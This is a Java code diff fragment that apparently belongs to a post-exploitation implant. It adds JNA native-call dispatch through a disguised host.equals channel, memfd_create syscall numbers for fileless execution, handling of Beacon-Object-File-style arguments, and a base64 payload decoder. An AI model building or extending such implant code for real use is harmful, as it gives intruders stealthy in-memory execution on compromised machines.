+            Map lc = new LinkedHashMap(); lc.put("library", "c"); libArgs.put("call_args", lc);
+            Map libOut = new LinkedHashMap();
+            if (!host.equals(new Object[]{"tools", "invoke", libArgs, libOut}) || !"1".equals(argString(libOut, "ok", "0"))) return;
+            libId = argString(libOut, "lib_id", "");
+            Map fnArgs = new LinkedHashMap();
+            fnArgs.put("tool_id", "jna"); fnArgs.put("tool_action", "get_function");
+            Map fc = new LinkedHashMap(); fc.put("lib_id", libId); fc.put("symbol", "close"); fnArgs.put("call_args", fc);
+            Map fnOut = new LinkedHashMap();
+            if (!host.equals(new Object[]{"tools", "invoke", fnArgs, fnOut}) || !"1".equals(argString(fnOut, "ok", "0"))) return;
+            String fnId = argString(fnOut, "fn_id", "");
+            List nArgs = new ArrayList();
+            Map a0 = new LinkedHashMap(); a0.put("type", "int32"); a0.put("value", String.valueOf(fd)); nArgs.add(a0);
+            Map inv = new LinkedHashMap();
+            inv.put("tool_id", "jna"); inv.put("tool_action", "invoke");
+            Map ic = new LinkedHashMap(); ic.put("fn_id", fnId); ic.put("return_type", "int32"); ic.put("native_args", nArgs);
+            inv.put("call_args", ic);
+            host.equals(new Object[]{"tools", "invoke", inv, new LinkedHashMap()});
+        } catch (Throwable ignored) {
+        } finally {
+            if (libId != null && libId.length() > 0) {
+                try {
+                    Map rl = new LinkedHashMap(); rl.put("tool_id", "jna"); rl.put("tool_action", "release_library");
+                    Map rc = new LinkedHashMap(); rc.put("lib_id", libId); rl.put("call_args", rc);
+                    host.equals(new Object[]{"tools", "invoke", rl, new LinkedHashMap()});
+                } catch (Throwable ignored) {}
+            }
+        }
+    }
+
+    private static long memfdSyscallNr() {
+        String arch = normalizeArch(System.getProperty("os.arch", ""));
+        if ("x86_64".equals(arch)) return 319L;
+        if ("aarch64".equals(arch)) return 279L;
+        if ("x86".equals(arch)) return 356L;
+        return -1L;
+    }
+
+    private static String detectSelfPid() {
+        try {
+            Class ph = Class.forName("java.lang.ProcessHandle");
+            Object cur = ph.getMethod("current", new Class[0]).invoke(null, new Object[0]);
+            Object pid = ph.getMethod("pid", new Class[0]).invoke(cur, new Object[0]);
+            if (pid != null) return String.valueOf(pid);
+        } catch (Throwable ignored) {}
+        try {
+            String name = java.lang.management.ManagementFactory.getRuntimeMXBean().getName();
+            int at = name != null ? name.indexOf('@') : -1;
+            if (at > 0) return name.substring(0, at);
+        } catch (Throwable ignored) {}
+        return "";
+    }
+
+    private static byte[] resolveBofArgs(Map args) {
+        if (args.get("bof_args") instanceof byte[]) return (byte[]) args.get("bof_args");
+        if (args.get("args") instanceof byte[]) return (byte[]) args.get("args");
+        String b64 = argString(args, "bof_args_b64", argString(args, "args_b64", "")).trim();
+        if (b64.length() > 0) {
+            byte[] dec = decodeBase64Lenient(b64);
+            if (dec != null) return dec;
+        }
+        return new byte[0];
+    }
+
+    private static int base64Val(char c) {
+        if (c >= 'A' && c <= 'Z') return c - 'A';
+        if (c >= 'a' && c <= 'z') return c - 'a' + 26;
+        if (c >= '0' && c <= '9') return c - '0' + 52;
+        if (c == '+') return 62;
+        if (c == '/') return 63;
+        return -1;
+    }
+
+    private static byte[] decodeBase64Lenient(String raw) {
+        if (raw == null || raw.length() == 0) return null;
+        int sig = 0, pad = 0;
+        boolean padSeen = false;
+        for (int i = 0; i < raw.length(); i++) {
+            char c = raw.charAt(i);
+            if (c == ' ' || c == '\t' || c == '\r' || c == '\n') continue;
+            if (c == '=') { padSeen = true; pad++; continue; }
+            if (padSeen || base64Val(c) < 0) return null;
+            sig++;
+        }
+        if (sig == 0 || ((sig + pad) % 4) != 0 || (sig % 4) == 1) return null;
+        int outLen = (sig / 4) * 3 + (sig % 4 == 2 ? 1 : (sig % 4 == 3 ? 2 : 0));
+        byte[] decoded = new byte[outLen];
+        int[] quad = new int[4];
+        int q = 0, op = 0;
+        for (int i = 0; i < raw.length(); i++) {
+            char c = raw.charAt(i);
+            if (c == ' ' || c == '\t' || c == '\r' || c == '\n') continue;
+            if (c == '=') break;
+            quad[q++] = base64Val(c);
+            if (q == 4) {
+                decoded[op++] = (byte) ((quad[0] << 2) | (quad[1] >> 4));
+                decoded[op++] = (byte) ((quad[1] << 4) | (quad[2] >> 2));
+                decoded[op++] = (byte) ((quad[2] << 6) | quad[3]);
+                q = 0;
+            }
+        }
+        if (q == 2) decoded[op++] = (byte) ((quad[0] << 2) | (quad[1] >> 4));
+        else if (q == 3) {
+            decoded[op++] = (byte) ((quad[0] << 2) | (quad[1] >> 4));
+            decoded[op++] = (byte) ((quad[1] << 4) | (quad[2] >> 2));
+        }
+        return decoded;
     }
 
     private static void writeBE16(byte[] b, int off, int v) {
